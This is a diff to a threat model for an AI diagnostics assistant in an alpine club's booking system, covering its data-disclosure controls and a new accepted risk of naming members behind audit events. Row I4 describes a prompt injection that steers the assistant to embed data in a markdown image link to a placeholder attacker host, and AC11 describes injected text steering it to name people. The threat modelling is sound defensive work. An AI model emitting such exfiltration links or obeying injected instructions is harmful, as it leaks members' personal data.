@@ -139,7 +139,7 @@ flowchart TD
 | T2 | **Tampering** | TB4 | A tool query is coaxed into mutating or reading a secret table. | No model SQL; fixed typed parameterised queries; SELECT-only role on an allowlist that excludes secret tables — and, on a column-restricted relation, excludes the withheld columns at the **server**, so `SELECT "ipAddress"` and `SELECT *` both fail with `42501`; read-only txn + statement timeout (ADR-001, ADR-007). |
 | R1 | **Repudiation** | TB2 | "Who read this member's data, and were they allowed?" | One audit row per tool call: tool id, auth outcome, counts, timing, hash — retained per the audit runbook (ADR-004). |
 | I1 | **Information disclosure** | TB2 | An over-scoped admin reads finance data with only `bookings:view`. | Every tool gates on its own `area:view`, fail-closed; cross-area tools require every area (AND) (ADR-002). |
-| I2 | **Information disclosure** | TB5 | Bulk PII or a raw provider payload is shipped to the model. | Names, email addresses and typed text only behind the personal-details tick; a record's **state** (statuses, dates, amounts, record ids) for a record the operator chose (owner decision, 18 Dec 2026); **with no tick at all**, for the records directly linked to it, one step only (owner decision, 19 Dec 2026, [recorded on pull request #5860](https://github.com/thatskiff33/AlpineClubBookingsNZ/pull/5860#issuecomment-7845491654) and quoted under "Residual risks" below); and — with the search tick on — for one of at most three records an exact search found (the lane's reading of the owner's "GO broader"; AC10; what is still refused is in [ADR-004 §1](decisions/ADR-004-sensitive-context-retention-redaction-audit-metadata.md#still-refused-and-why)); bounded/redacted typed excerpts only; no raw payloads; an acknowledged provider disclosure; retention arranged with the provider on the club's account (ADR-003, ADR-004, ADR-006). |
+| I2 | **Information disclosure** | TB5 | Bulk PII or a raw provider payload is shipped to the model. | Names, email addresses and typed text only behind the personal-details tick; a record's **state** (statuses, dates, amounts, record ids) for a record the operator chose (owner decision, 18 Dec 2026); **with no tick at all**, for the records directly linked to it, one step only (owner decision, 19 Dec 2026, [recorded on pull request #5860](https://github.com/thatskiff33/AlpineClubBookingsNZ/pull/5860#issuecomment-7845491654) and quoted under "Residual risks" below); and — with the search tick on — for one of at most three records an exact search found (the lane's reading of the owner's "GO broader"; AC10; what is still refused is in [ADR-004 §1](decisions/ADR-004-sensitive-context-retention-redaction-audit-metadata.md#still-refused-and-why)); and, behind the personal-details tick, the name recorded against at most three audit events a question, in the caller's own areas (owner decision, 18 Dec 2026, ALP-946; AC11); bounded/redacted typed excerpts only; no raw payloads; an acknowledged provider disclosure; retention arranged with the provider on the club's account (ADR-003, ADR-004, ADR-006). |
 | I3 | **Information disclosure** | TB1/TB2 | Credentials leak via a tool, log, audit row, or answer. | Secrets are never in tool scope, never logged/audited/returned; metadata-only status (ADR-001, ADR-004). |
 | I4 | **Information disclosure** | TB7 | An injection in evidence steers the answer to embed authorized in-scope data in a markdown image/link (`![](https://attacker/?d=…)`) that the shell renders, beaconing it out of the admin's browser. | Model answer treated as untrusted output; shell renders inert text only (no auto-image, no arbitrary link, no `data:`); strict `img-src`/`connect-src` CSP blocks egress (ADR-008). |
 | D1 | **Denial of service / spend** | TB3/TB5 | A crafted question drives an unbounded tool loop or spend spike. | Dedicated fail-closed budget; per-round-trip reserve; hard loop-round/tool/timeout bounds; per-IP/admin/global limiters (ADR-005). |
@@ -194,6 +194,11 @@ flowchart TD
   withholds — so the correlation channel is at every point at least as strict as the
   surface that permission already opens. What the domain permission buys is the
   domain's **own** events: the payment, the booking, the member's own account change.
+  The five event-actor entries (ALP-946) follow the same split: each needs the same
+  areas as its domain's correlation entry and matches an event only inside that
+  entry's own categories, so a reference from a domain the caller cannot read finds
+  nothing. They add the recorded member's name, which that same audit-log screen
+  already shows; AC11 is what they open.
   `docs/ai-diagnostics/tool-pack-support.md` carries the full category → entry
   mapping, and it is the reference for anyone extending the taxonomy in AID-6B/6C.
 - **AC5 — Stale-role escalation.** An admin whose finance role was just revoked
@@ -242,7 +247,44 @@ flowchart TD
   With the search tick off none of this is reachable: the assistant can read only
   what the operator chose and, one step only, what is directly linked to it — the
   linked records' state with no tick, their names only with the personal-details
-  tick.
+  tick. The exceptions are audit events, which are not records an operator chooses, and
+  the member one was recorded against (AC11).
+
+- **AC11 — Naming people through the audit trail (accepted, bounded).** Text somebody
+  else wrote steers the assistant, or a curious admin asks it, to name the members
+  behind audit events that have nothing to do with the selected record. → Not closed.
+  With the personal-details tick on, **up to three people a question** can be named,
+  from any event id the assistant holds in that domain. They need not be in the
+  selected records, and they are on top of AC10's three searched records. This is what
+  the owner's decision of 18 Dec 2026 (ALP-946) accepted; the bounds are the lane's:
+  - no tick, no name, and a tick made under wording that did not mention these lookups is
+    no tick for them. That refusal's audit row reads `recordConsentTick: "granted"` beside
+    `sensitiveInclusion: "refused"`;
+  - a fourth lookup in a question is refused, and a lookup that finds nothing still
+    counts, so guessing costs the same as asking;
+  - the line under the answer counts the events whose member's name it was given, so a lookup the
+    operator did not ask for is visible;
+  - each lookup takes one exact event id and the domain's own areas, and there is no
+    search by person;
+  - the member's id is never returned, and a name adds nobody to the question by itself.
+    With the **search** tick on as well, and access to Membership, the assistant can
+    search for that name, and an exact search on what it finds can join that member, as
+    one of AC10's three;
+  - someone who has deleted their account is never named;
+  - the name is reported as the member **recorded against** the event, who may be the
+    person it was about, so it cannot be quoted as proof;
+  - `support:view` already opens the audit log, which shows every event's actor. What is
+    new is that a name reaches the provider;
+  - each lookup is its own audit row, and the answer is rendered as inert text (AC8).
+
+  **A leaked diagnostics database credential is worse than that.** Whoever holds it
+  bypasses the tick and the limit, and could list each named person's recorded activity
+  for as long as audit rows are kept
+  ([ADR-007](decisions/ADR-007-least-privilege-select-only-database-credential.md#addendum-18-dec-2026-the-audit-actor-and-email-delivery)).
+  The summary, details, metadata and network fields stay out of its reach. It also reads
+  the kind and time of every email the site records, and who a booking email was for. Who
+  sign-in, account and other mail was for can often be inferred; the same section of
+  ADR-007 records that as the lane's assessment, not the owner's decision.
 
 ## Fail-closed control matrix
 
@@ -302,6 +344,14 @@ Every trigger produces a structured, non-spending, non-mutating fallback
 
   What is still refused, and why, is listed in
   [ADR-004 §1](decisions/ADR-004-sensitive-context-retention-redaction-audit-metadata.md#still-refused-and-why).
+- **Who an audit event was recorded against, and email delivery** — **decided by the
+  owner on 18 December 2026 (Sekreton ALP-946).** DECIDED, 18 Dec 2026 (owner, decision pop-up in the Sekreton lane session): fix, loosen and simplify AI Diagnostics. This item relaxes the AuditLog actor exclusion and adds email delivery evidence, as the owner chose.
+  What that accepts is naming the member recorded against an audit event. The tick, the
+  limit of three, the area rule and the wording are the lane's. So is AC11's assessment of
+  a leaked database credential, including that who other mail was for can be inferred: that
+  was not put to the owner. The email delivery tool adds no new reach, because it reads one
+  record in the investigation and returns no address, wording or id. The credential's own
+  reach is wider, and AC11 says how.
 - **Provider-side processing.** Excerpts are processed outside NZ; mitigated by
   the acknowledged disclosure, bounded/redacted excerpts, opt-in PII, and
   whatever retention the club arranges with the provider (ADR-004, ADR-006) —
